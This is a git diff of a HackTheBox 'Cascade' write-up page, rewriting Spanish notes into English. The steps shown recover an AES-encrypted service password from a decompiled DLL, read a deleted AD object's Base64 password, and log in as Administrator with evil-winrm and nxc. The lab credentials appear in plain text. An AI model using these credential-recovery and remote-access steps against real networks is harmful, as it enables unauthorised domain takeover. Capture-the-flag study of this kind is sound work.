@@ -3,7 +3,6 @@ description: >-
   Cascade HackTheBox Medium writeup covering anonymous LDAP enumeration, VNC
   credential recovery, WinRM access, and Active Directory Recycle Bin
   investigation.
-hidden: true
 icon: microsoft
 ---
 
@@ -425,11 +424,9 @@ The `Ldap` table contains an encrypted password for `ArkSvc`:
 
 <figure><img src="../../.gitbook/assets/image (1835).png" alt=""><figcaption></figcaption></figure>
 
-***
+#### Recover the ArkSvc password
 
-luego vamos a analizar los ficheros .exe y dll
-
-vamos a usar el tool ilspy paraextracer el c#
+The audit application uses `CascCrypto.dll` to decrypt LDAP credentials. Decompile the DLL with ILSpy to inspect the decryption routine:
 
 {% embed url="https://github.com/icsharpcode/ilspy" %}
 
@@ -439,13 +436,15 @@ ilspy /workspace/exploit/Audit/CascCrypto.dll
 ```
 {% endcode %}
 
-y si lo desocmpilamos vemos una funcion decrypt con una key ASES IV &#x20;
+The `Decrypt` function exposes the AES initialization vector:
 
-* 1tdyjCbY1Ix49842
+```
+1tdyjCbY1Ix49842
+```
 
 <figure><img src="../../.gitbook/assets/image.png" alt=""><figcaption></figcaption></figure>
 
-y si analizamos con strings vemos la secret key&#x20;
+The application binary contains the AES key. Extract Unicode strings from `CascAudit.exe`:
 
 {% code overflow="wrap" %}
 ```bash
@@ -453,27 +452,27 @@ strings CascAudit.exe -e l
 ```
 {% endcode %}
 
-* c4scadek3y654321
+```
+c4scadek3y654321
+```
 
 <figure><img src="../../.gitbook/assets/image (1836).png" alt=""><figcaption></figcaption></figure>
 
-ahora on todos estos elemnos podemos desencriptar la password
+Decrypt the `ArkSvc` ciphertext from the `Ldap` table with these values:
 
-|                                | Value                    |
-| ------------------------------ | ------------------------ |
-| AES Encrypted Text             | BQO5l5Kj9MdErXx6Q6AGOw== |
-| IV Used During Encryption      | 1tdyjCbY1Ix49842         |
-| Secret Key used for Encryption | c4scadek3y654321         |
+| Input                 | Value                      |
+| --------------------- | -------------------------- |
+| AES ciphertext        | `BQO5l5Kj9MdErXx6Q6AGOw==` |
+| Initialization vector | `1tdyjCbY1Ix49842`         |
+| AES key               | `c4scadek3y654321`         |
 
-if we put all of these elemetns in a online tool like this to decryt aes&#x20;
+Use an AES decryption tool with those inputs:
 
 {% embed url="https://www.devglan.com/online-tools/aes-encryption-decryption" %}
 
 <figure><img src="../../.gitbook/assets/image (1837).png" alt=""><figcaption></figcaption></figure>
 
-we have the final password : w3lc0meFr31nd
-
-and we see is the valid password from&#x20;
+The decrypted password is `w3lc0meFr31nd`. Confirm it for `ArkSvc`:
 
 {% code overflow="wrap" %}
 ```bash
@@ -481,12 +480,66 @@ nxc smb 10.129.8.2 -u 'ArkSvc' -p 'w3lc0meFr31nd'
 ```
 {% endcode %}
 
-nos conectamos&#x20;
+Connect through WinRM:
 
 {% code overflow="wrap" %}
 ```bash
-nxc winrm 10.129.8.2 -u 'ArkSvc' -p 'w3lc0meFr31nd'
+evil-winrm -i 10.129.8.2 -u 'ArkSvc' -p 'w3lc0meFr31nd'
 ```
 {% endcode %}
 
 <figure><img src="../../.gitbook/assets/image (1838).png" alt=""><figcaption></figcaption></figure>
+
+#### Recover the Administrator password
+
+BloodHound shows that `ArkSvc` belongs to **IT** and **AD Recycle Bin**. The latter group can read deleted Active Directory objects.
+
+<figure><img src="../../.gitbook/assets/image (1839).png" alt=""><figcaption></figcaption></figure>
+
+List deleted objects and their properties:
+
+{% code overflow="wrap" %}
+```powershell
+Get-ADObject -filter 'isDeleted -eq $true' -includeDeletedObjects -Properties *
+```
+{% endcode %}
+
+The deleted `TempAdmin` object exposes a Base64-encoded password:
+
+```
+YmFDVDNyMWFOMDBkbGVz
+```
+
+<figure><img src="../../.gitbook/assets/image (1840).png" alt=""><figcaption></figcaption></figure>
+
+Decode the value:
+
+{% code overflow="wrap" %}
+```bash
+echo 'YmFDVDNyMWFOMDBkbGVz' | base64 -d
+```
+{% endcode %}
+
+```
+baCT3r1aN00dles
+```
+
+The earlier meeting notes state that `TempAdmin` shares the Administrator password. Confirm the credential:
+
+{% code overflow="wrap" %}
+```bash
+nxc smb 10.129.8.2 -u 'Administrator' -p 'baCT3r1aN00dles'
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (1841).png" alt=""><figcaption></figcaption></figure>
+
+Connect as `Administrator` and retrieve `root.txt`:
+
+{% code overflow="wrap" %}
+```bash
+evil-winrm -i 10.129.8.2 -u 'Administrator' -p 'baCT3r1aN00dles'
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (1842).png" alt=""><figcaption></figcaption></figure>
